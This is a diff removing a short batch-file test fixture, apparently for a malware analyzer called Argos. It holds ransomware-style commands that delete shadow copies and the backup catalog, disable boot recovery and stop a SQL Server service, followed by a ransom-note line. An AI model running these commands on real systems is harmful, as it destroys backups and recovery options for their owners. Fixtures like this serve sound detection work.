@@ -1,7 +1,0 @@
-@echo off
-rem HARMLESS TEXT FIXTURE for Argos analyzer tests. These strings do nothing; do not execute.
-vssadmin delete shadows /all /quiet
-bcdedit /set {default} recoveryenabled no
-wbadmin delete catalog -quiet
-net stop MSSQLSERVER
-echo YOUR FILES ARE ENCRYPTED. Contact us.
